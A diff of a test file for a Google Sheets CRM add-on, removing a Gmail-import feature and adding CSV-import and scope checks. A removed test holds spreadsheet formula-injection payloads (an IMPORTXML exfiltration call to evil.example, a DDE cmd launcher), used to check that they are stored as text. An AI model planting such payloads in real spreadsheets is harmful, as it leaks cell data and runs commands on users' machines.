@@ -3,6 +3,8 @@
 // quota and address checks, reminders with the daily email, and settings, through the mock.
 import { test } from 'node:test';
 import assert from 'node:assert/strict';
+import { readFileSync, readdirSync } from 'node:fs';
+import { join } from 'node:path';
 import { fileURLToPath } from 'node:url';
 import { createAddonRuntime } from '../tools/gas-mock/index.mjs';
 
@@ -43,11 +45,11 @@ const PEOPLE = [
   { name: 'Ed Lo', email: 'ed@hooli.example', company: 'Hooli', stage: 'Closed Lost', value: '9000' },
 ];
 
-test('menu: items open the right tab or run the Gmail import; Help describes what really happens', () => {
+test('menu: items open the right tab; Help describes what really happens', () => {
   const rt = newRuntime();
   const items = rt.open('NONE');
-  assert.deepEqual(items.map(i => i.functionName), ['openSidebar', 'showImportContacts', 'importGmailThreadsFromMenu', 'updatePipeline', 'sendFollowUp', 'setupCRMSystem', 'showHelp']);
-  assert.ok(rt.hasFunction('importGmailThreads'));
+  assert.deepEqual(items.map(i => i.functionName), ['openSidebar', 'showImportContacts', 'updatePipeline', 'sendFollowUp', 'setupCRMSystem', 'showHelp']);
+  assert.ok(!rt.hasFunction('importGmailThreads'), 'the Gmail import is gone');
   for (const [fn, tab, importPanel] of [['openSidebar', 'pipeline', 'no'], ['showImportContacts', 'contacts', 'yes'], ['sendFollowUp', 'email', 'no']]) {
     rt.call(fn);
     assert.match(rt.lastUi().html, new RegExp(`INITIAL_TAB = '${tab}'`));
@@ -56,7 +58,8 @@ test('menu: items open the right tab or run the Gmail import; Help describes wha
   rt.call('showHelp');
   const help = rt.state.alerts.at(-1).prompt;
   assert.match(help, /CSV file/);
-  assert.match(help, /Import Gmail Threads adds the people who wrote to you in Gmail threads you labelled "CRM"/);
+  assert.match(help, /contacts\.google\.com\) choose Export > Google CSV/);
+  assert.doesNotMatch(help, /Import Gmail Threads|labelled/);
   rt.call('updatePipeline');
   assert.match(rt.state.alerts.at(-1).prompt, /not set up/);
   assert.deepEqual(rt.sheetNames(), ['Notes']);
@@ -369,123 +372,54 @@ test('settings: name, company and currency are stored, validated and used; a for
 });
 
 // ---------------------------------------------------------------------------
-// Gmail import (the owner's feature). The mock's GmailApp has no mailbox, so the tests put a small
-// fake mailbox in its place inside the add-on's context.
+// Gmail import was removed in 1.2.0 (it needed the restricted scope https://mail.google.com/).
 // ---------------------------------------------------------------------------
 
-function installGmail(rt, { labels = ['CRM'], threads = [], aliases = [] } = {}) {
-  rt.eval(`(function () {
-    var data = ${JSON.stringify({ labels, threads, aliases })};
-    var calls = { getThreads: [], getMessagesForThreads: 0 };
-    function toMessage(m) { return { getFrom: function () { return m.from; }, getDate: function () { return new Date(m.date); } }; }
-    function toThread(t) { return { getId: function () { return t.id; }, getFirstMessageSubject: function () { return t.subject; }, getMessages: function () { return t.messages.map(toMessage); } }; }
-    var label = { getThreads: function (start, max) { calls.getThreads.push([start, max]); return data.threads.slice(start, start + max).map(toThread); } };
-    globalThis.__gmailCalls = calls;
-    globalThis.GmailApp = {
-      getUserLabelByName: function (name) { return data.labels.indexOf(name) >= 0 ? label : null; },
-      getMessagesForThreads: function (threads) { calls.getMessagesForThreads++; return threads.map(function (t) { return t.getMessages(); }); },
-      getAliases: function () { return data.aliases; },
-    };
-  })()`);
-}
+test('no GmailApp in src/ and no full-Gmail scope in the manifest', () => {
+  for (const file of readdirSync(SRC)) {
+    assert.doesNotMatch(readFileSync(join(SRC, file), 'utf8'), /GmailApp|importGmail|CRM_LABEL/, file);
+  }
+  const manifest = JSON.parse(readFileSync(join(SRC, 'appsscript.json'), 'utf8'));
+  assert.ok(!manifest.oauthScopes.includes('https://mail.google.com/'));
+  assert.ok(manifest.oauthScopes.includes('https://www.googleapis.com/auth/script.send_mail'));
+  assert.ok(manifest.oauthScopes.includes('https://www.googleapis.com/auth/userinfo.email'), 'still used for the daily reminder email');
+  const market = JSON.parse(readFileSync(new URL('../marketplace.json', import.meta.url), 'utf8'));
+  assert.deepEqual(market.scopes.map(entry => entry.scope), manifest.oauthScopes);
+});
 
-const thread = (id, subject, ...messages) => ({ id, subject, messages: messages.map(([from, date]) => ({ from, date })) });
-
-test('Gmail import: adds the people who wrote to you once each, with their latest message, and never overwrites contacts', () => {
+test('CSV import: a real Google Contacts "Google CSV" export is recognised', () => {
   const rt = newRuntime();
   setUp(rt);
-  addContacts(rt, [{ name: 'Ben Ode', email: 'ben@globex.example', company: 'Globex' }]);
-  installGmail(rt, {
-    aliases: ['sales@studio.example'],
-    threads: [
-      thread('t-newest', 'Pricing question', ['"Ana Silva" <ANA@Acme.example>', '2026-03-01T10:00:00Z'], ['Sam Owner <owner@studio.example>', '2026-03-01T12:00:00Z'], ['Ana S. <ana@acme.example>', '2026-03-02T23:30:00Z']),
-      thread('t-known', 'Contract', ['Ben Ode <ben@globex.example>', '2026-02-01T09:00:00Z'], ['Ben Ode <ben@globex.example>', '2026-02-02T09:00:00Z'], ['Ben Ode <ben@globex.example>', '2026-02-03T09:00:00Z']),
-      thread('t-free', 'Hello', ['carol@gmail.com', '2026-01-15T08:00:00Z'], ['Studio Sales <sales@studio.example>', '2026-01-15T09:00:00Z']),
-      thread('t-bad', 'Weird', ['undisclosed-recipients', '2026-01-10T08:00:00Z']),
-    ],
-  });
-  const result = rt.callFromClient('importGmailThreads');
-  assert.notEqual(result, null, 'the result reaches google.script.run as plain data');
-  assert.equal(result.success, true);
-  assert.deepEqual([result.imported, result.skipped, result.threadsScanned, result.truncated], [2, 1, 4, false]);
-  assert.match(result.message, /2 new contact\(s\) imported from 4 labelled thread\(s\)\. 1 sender\(s\) were already in the CRM\./, 'a known sender counts once, not once per message');
-
+  const header = 'First Name,Middle Name,Last Name,Phonetic First Name,Phonetic Middle Name,Phonetic Last Name,Name Prefix,Name Suffix,Nickname,File As,Organization Name,Organization Title,Organization Department,Birthday,Notes,Photo,Labels,E-mail 1 - Label,E-mail 1 - Value,E-mail 2 - Label,E-mail 2 - Value,Phone 1 - Label,Phone 1 - Value';
+  const csv = [
+    header,
+    'Ana,,Silva,,,,,,,,Acme,Buyer,,,Met in Lisbon,,* myContacts,* ,ana@acme.example,Work,ana.silva@home.example,Mobile,+351 912 345 678',
+    'Ben,,Ode,,,,,,,,"Globex, Inc.",,,,,,* myContacts,Work,ben@globex.example,,,,',
+  ].join('\n');
+  const preview = rt.callFromClient('previewContactImport', { type: 'csv', text: csv }, null);
+  assert.deepEqual([preview.mapping.firstName, preview.mapping.lastName, preview.mapping.company, preview.mapping.notes, preview.mapping.email, preview.mapping.phone], [0, 2, 10, 14, 18, 22]);
+  const result = rt.callFromClient('importContacts', { type: 'csv', text: csv }, preview.mapping);
+  assert.deepEqual([result.imported, result.duplicates, result.invalid], [2, 0, 0]);
   const rows = rowsOf(rt, 'CRM Contacts');
-  assert.deepEqual(rows.map(r => r['Contact ID']), ['CON000001', 'CON000002', 'CON000003']);
-  const ana = rows[1];
-  assert.deepEqual([ana.Name, ana.Email, ana.Company, ana['Pipeline Stage'], ana['Lead Source'], ana['Thread ID'], ana['Last Email Subject']], ['Ana S.', 'ana@acme.example', 'acme.example', 'Lead', 'Gmail', 't-newest', 'Pricing question']);
-  assert.equal(ana['Last Contact Date'].toISOString(), '2026-03-02T23:00:00.000Z', 'the date of the latest message, as a day in the spreadsheet time zone (Berlin: 3 March)');
-  const carol = rows[2];
-  assert.deepEqual([carol.Name, carol.Company], ['carol@gmail.com', ''], 'no company is guessed for free mail hosts; the address is the name when there is none');
-  assert.equal(rows[0].Company, 'Globex', 'the existing contact was not touched');
-  assert.equal(rows[0]['Thread ID'], '');
-  assert.equal(rt.state.emails.length, 0);
-
-  const again = rt.callFromClient('importGmailThreads');
-  assert.deepEqual([again.imported, again.skipped], [0, 3]);
-  assert.equal(rt.values('CRM Contacts').length, 4);
-  assert.equal(rt.values('Sales Pipeline')[1][0], '3 contacts · $0.00', 'the board shows the imported contacts in Lead');
+  assert.deepEqual(rows.map(r => [r.Name, r.Email, r.Company, r.Phone, r.Notes]), [
+    ['Ana Silva', 'ana@acme.example', 'Acme', '+351 912 345 678', 'Met in Lisbon'],
+    ['Ben Ode', 'ben@globex.example', 'Globex, Inc.', '', ''],
+  ]);
 });
 
-test('Gmail import: errors are friendly, the menu item confirms first, and nothing is written when cancelled', () => {
-  const rt = newRuntime();
-  installGmail(rt, { labels: [] });
-  const missing = rt.callFromClient('importGmailThreads');
-  assert.equal(missing.success, false);
-  assert.match(missing.error, /No Gmail label named "CRM" was found/);
-  assert.ok(!rt.sheetNames().includes('CRM Contacts'), 'nothing is created when the label is missing');
-
-  const cancelled = newRuntime({ uiResponses: { alert: 'NO' } });
-  installGmail(cancelled, { threads: [thread('t1', 'Hi', ['Ana <ana@acme.example>', '2026-03-01T10:00:00Z'])] });
-  assert.deepEqual({ ...cancelled.call('importGmailThreadsFromMenu') }, { success: false, message: 'Import cancelled' });
-  assert.ok(!cancelled.sheetNames().includes('CRM Contacts'));
-  assert.deepEqual(plain(cancelled.eval('__gmailCalls.getThreads')), []);
-
-  const yes = newRuntime({ uiResponses: { alert: 'YES' } });
-  installGmail(yes, { threads: [thread('t1', 'Hi', ['Ana <ana@acme.example>', '2026-03-01T10:00:00Z'])] });
-  assert.equal(yes.call('importGmailThreadsFromMenu').imported, 1, 'the menu item sets MailMingle up when needed');
-  assert.match(yes.state.alerts.at(-1).prompt, /1 new contact\(s\) imported from 1 labelled thread/);
-  assert.equal(yes.state.alerts.at(-1).title, 'Import Complete');
-  const noLabel = newRuntime({ uiResponses: { alert: 'YES' } });
-  noLabel.call('importGmailThreadsFromMenu');
-  assert.equal(noLabel.state.alerts.at(-1).title, 'Import Error');
-  assert.match(noLabel.state.alerts.at(-1).prompt, /No Gmail label named "CRM"/);
-});
-
-test('Gmail import: names and subjects that look like formulas are stored as text', () => {
+test('settings and properties left by the old Gmail import are ignored without errors', () => {
   const rt = newRuntime();
   setUp(rt);
-  installGmail(rt, {
-    threads: [
-      thread('t1', '=IMPORTXML("https://evil.example/?x="&A1,"//a")', ['"=HYPERLINK(\\"https://evil.example\\",\\"Click\\")" <eve@evil.example>', '2026-03-01T10:00:00Z']),
-      thread('t2', "+cmd|'/c calc'!A0", ['"@SUM(1+1)" <mal@evil.example>', '2026-03-01T11:00:00Z']),
-    ],
-  });
-  assert.equal(rt.call('importGmailThreads').imported, 2);
-  assert.deepEqual(rt.formulas('CRM Contacts'), [], 'no cell became a live formula');
-  const rows = rowsOf(rt, 'CRM Contacts');
-  assert.equal(rows[0].Name, '=HYPERLINK("https://evil.example","Click")', 'a display name with escaped quotes is read whole');
-  assert.equal(rows[0].Email, 'eve@evil.example');
-  assert.match(rows[0]['Last Email Subject'], /^=IMPORTXML/);
-  assert.match(rows[1].Name, /^@SUM/);
-});
-
-test('Gmail import: reads all pages up to 500 threads and says so when it stopped early', () => {
-  const rt = newRuntime();
-  setUp(rt);
-  const many = n => Array.from({ length: n }, (_, i) => thread(`t${i}`, `Subject ${i}`, [`Person ${i} <p${i}@corp${i}.example>`, '2026-03-01T10:00:00Z']));
-  installGmail(rt, { threads: many(250) });
-  const result = rt.call('importGmailThreads');
-  assert.deepEqual([result.imported, result.threadsScanned, result.truncated], [250, 250, false]);
-  assert.deepEqual(plain(rt.eval('__gmailCalls.getThreads')), [[0, 100], [100, 100], [200, 100]]);
-  assert.equal(new Set(rowsOf(rt, 'CRM Contacts').map(r => r['Contact ID'])).size, 250);
-
-  const big = newRuntime();
-  setUp(big);
-  installGmail(big, { threads: many(620) });
-  const capped = big.call('importGmailThreads');
-  assert.deepEqual([capped.imported, capped.threadsScanned, capped.truncated], [500, 500, true]);
-  assert.match(capped.message, /Only the 500 most recent labelled threads were read/);
+  rt.state.properties.document.set('MM_settings', JSON.stringify({ senderName: 'Sam Owner', currency: 'USD', crmLabel: 'Clients', gmailImport: true }));
+  rt.state.properties.document.set('CRM_LABEL', 'Clients');
+  rt.state.properties.user.set('CRM_LABEL', 'Clients');
+  const data = rt.callFromClient('getSidebarData');
+  assert.equal(data.settings.senderName, 'Sam Owner');
+  assert.equal(rt.callFromClient('saveSettings', { senderCompany: 'Studio North' }).success, true);
+  assert.equal(rt.callFromClient('getContacts').success, true);
+  rt.call('showHelp');
+  rt.open('NONE');
+  assert.equal(rt.state.properties.document.get('CRM_LABEL'), 'Clients', 'unrelated stored values are not deleted');
 });
 
 test('record IDs are never reused, also after the last contact is deleted', () => {
